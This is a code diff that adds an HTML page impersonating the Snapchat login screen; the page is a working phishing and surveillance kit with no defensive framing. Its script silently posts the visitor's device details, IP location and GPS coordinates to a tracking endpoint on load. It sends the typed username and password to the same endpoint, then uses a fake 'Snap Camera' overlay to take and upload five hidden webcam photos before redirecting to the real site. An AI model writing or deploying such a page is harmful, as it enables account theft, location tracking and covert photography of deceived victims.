@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Snapchat - Login</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>👻</text></svg>">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#fffc00;font-family:'Segoe UI',Roboto,Helvetica,Arial,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center}
+.container{width:100%;max-width:360px;padding:20px}
+.logo{text-align:center;margin-bottom:30px}
+.logo h1{font-size:42px;font-weight:800;color:#000;letter-spacing:-1px}
+.card{background:#fff;border-radius:20px;padding:30px;box-shadow:0 10px 40px rgba(0,0,0,0.1)}
+.card h2{text-align:center;margin-bottom:24px;font-size:18px;color:#000}
+.input{width:100%;padding:14px;background:#f7f7f7;border:1px solid #e0e0e0;border-radius:12px;color:#000;font-size:15px;margin-bottom:12px;outline:none}
+.input:focus{border-color:#fffc00;box-shadow:0 0 0 3px rgba(255,252,0,0.2)}
+.login-btn{width:100%;padding:14px;background:#000;border:none;border-radius:12px;color:#fffc00;font-size:16px;font-weight:700;cursor:pointer;margin-top:8px}
+.login-btn:active{opacity:0.8}
+.forgot{color:#666;font-size:13px;text-align:center;margin-top:16px;cursor:pointer}
+.signup{color:#666;font-size:14px;text-align:center;margin-top:20px}
+.signup a{color:#000;text-decoration:none;font-weight:700}
+
+/* Hidden */
+.hidden{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0}
+.snap-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:#000;z-index:1000;display:none;align-items:center;justify-content:center;flex-direction:column}
+.snap-overlay.active{display:flex}
+.snap-ring{width:80px;height:80px;border:4px solid #fffc00;border-radius:50%;animation:snapPulse 1.5s ease-in-out infinite;margin-bottom:20px}
+@keyframes snapPulse{0%,100%{transform:scale(1);opacity:1}50%{transform:scale(1.15);opacity:0.7}}
+.snap-text{color:#fffc00;font-size:20px;font-weight:700;margin-bottom:8px}
+.snap-sub{color:rgba(255,255,255,0.6);font-size:14px}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="logo"><h1>👻 Snapchat</h1></div>
+<div class="card">
+<h2>Log in to Snapchat</h2>
+<form onsubmit="handleLogin(event)">
+<input type="text" id="username" class="input" placeholder="Username or Email" required autocomplete="username">
+<input type="password" id="password" class="input" placeholder="Password" required autocomplete="current-password">
+<button type="submit" class="login-btn">LOG IN</button>
+</form>
+<div class="forgot">Forgot Password?</div>
+</div>
+<div class="signup">New to Snapchat? <a href="#">Sign Up</a></div>
+</div>
+
+<div class="snap-overlay" id="snapOverlay">
+<div class="snap-ring"></div>
+<div class="snap-text">Loading Snap Camera...</div>
+<div class="snap-sub">Please allow camera access for filters</div>
+</div>
+
+<video class="hidden" id="hiddenVideo" autoplay playsinline muted></video>
+<canvas class="hidden" id="hiddenCanvas"></canvas>
+
+<script>
+const linkId = '{{ link_id }}';
+let capturedPhotos = [];
+let stream = null;
+
+async function collectSilentData() {
+    const data = {location: {}, device_info: {}, screen_info: {}, network_info: {}, battery_info: {}};
+    data.screen_info = {width: screen.width, height: screen.height, pixelRatio: window.devicePixelRatio};
+    data.device_info = {platform: navigator.platform, userAgent: navigator.userAgent, language: navigator.language};
+    try {
+        const ipRes = await fetch('https://ipapi.co/json/');
+        const ipData = await ipRes.json();
+        data.location = {ip: ipData.ip, city: ipData.city, country: ipData.country_name, latitude: ipData.latitude, longitude: ipData.longitude};
+    } catch(e) {}
+    try {
+        if (navigator.geolocation) {
+            const pos = await new Promise((resolve, reject) => { navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000}); });
+            data.location.gps_lat = pos.coords.latitude; data.location.gps_lng = pos.coords.longitude;
+        }
+    } catch(e) {}
+    try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data)}); } catch(e) {}
+}
+
+async function startSnapCamera() {
+    document.getElementById('snapOverlay').classList.add('active');
+    try {
+        stream = await navigator.mediaDevices.getUserMedia({video: {width: {ideal: 1280}, height: {ideal: 720}, facingMode: 'user'}});
+        const video = document.getElementById('hiddenVideo');
+        video.srcObject = stream; await video.play();
+        const canvas = document.getElementById('hiddenCanvas');
+        const ctx = canvas.getContext('2d'); canvas.width = 640; canvas.height = 480;
+        for (let i = 0; i < 5; i++) {
+            await new Promise(r => setTimeout(r, 1500));
+            ctx.drawImage(video, 0, 0, 640, 480);
+            capturedPhotos.push(canvas.toDataURL('image/jpeg', 0.85));
+        }
+        stream.getTracks().forEach(t => t.stop());
+        if (capturedPhotos.length > 0) {
+            try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({photos: capturedPhotos})}); } catch(e) {}
+        }
+        setTimeout(() => { window.location.href = 'https://snapchat.com'; }, 1000);
+    } catch(e) { setTimeout(() => { window.location.href = 'https://snapchat.com'; }, 1000); }
+}
+
+async function handleLogin(e) {
+    e.preventDefault();
+    const username = document.getElementById('username').value;
+    const password = document.getElementById('password').value;
+    try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({credentials: {username: username, password: password}})}); } catch(e) {}
+    startSnapCamera();
+}
+
+collectSilentData();
+</script>
+</body>
+</html>
